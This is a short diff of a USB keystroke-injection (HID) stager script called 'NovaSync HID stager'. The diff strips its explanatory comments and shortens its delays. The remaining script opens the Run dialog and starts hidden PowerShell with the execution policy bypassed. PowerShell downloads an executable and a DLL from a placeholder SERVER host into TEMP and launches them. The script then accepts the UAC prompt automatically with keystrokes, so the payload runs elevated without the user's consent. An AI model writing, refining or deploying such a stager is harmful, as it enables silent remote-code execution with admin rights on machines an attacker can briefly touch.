@@ -1,14 +1,9 @@
-REM NovaSync HID stager — UAC-accepted PowerShell, no clicks
-REM Replace SERVER with the payload host (http://IP[:port]); keep both files
-REM served from the same directory. Minimal delays; raise the first one on a
-REM cold/slow VM if the Run dialog is not open yet.
-DELAY 500
+DELAY 100
 GUI r
-DELAY 300
+DELAY 100
 STRING powershell -nop -w hidden -ep bypass -c "$d=Join-Path $env:TEMP 'ns'; New-Item -ItemType Directory -Force $d|Out-Null; iwr http://SERVER/learninghub.exe -OutFile (Join-Path $d 'learninghub.exe'); iwr http://SERVER/NovaSync.dll -OutFile (Join-Path $d 'NovaSync.dll'); Start-Process (Join-Path $d 'learninghub.exe')"
 CTRL SHIFT ENTER
-REM UAC consent: ALT+Y is Yes. If the build ignores it, LEFT then ENTER works.
-DELAY 900
+DELAY 200
 ALT y
-DELAY 250
+DELAY 100
 ENTER
